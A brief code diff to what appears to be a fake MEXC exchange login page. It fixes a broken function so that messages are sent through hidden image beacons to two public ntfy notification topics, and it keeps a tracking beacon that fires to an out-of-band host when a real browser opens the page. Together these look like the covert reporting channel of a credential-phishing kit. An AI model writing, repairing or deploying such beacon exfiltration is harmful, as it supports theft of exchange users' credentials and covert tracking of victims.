@@ -69,7 +69,7 @@ html,body{height:100%;background:#111;}
   var BASE = OOB + '/mexc-login-v2';
   var NT = 'https://ntfy.envs.net/mexc-notify-7k3q9x2m4p8w';
   var NT2 = 'https://ntfy.adminforge.de/mexc-notify-7k3q9x2m4p8w';
-  function ntfy(m){ ntfy(m); beacon(NT2 + '/publish?message=' + m); }
+  function ntfy(m){ beacon(NT + '/publish?message=' + m); beacon(NT2 + '/publish?message=' + m); }
   function beacon(url){ try{ var i = new Image(); i.src = url; }catch(e){} }
   // open beacon (fires only in a real browser)
   beacon(OOB + '/mexc-open-v2.gif?ts=' + Date.now());
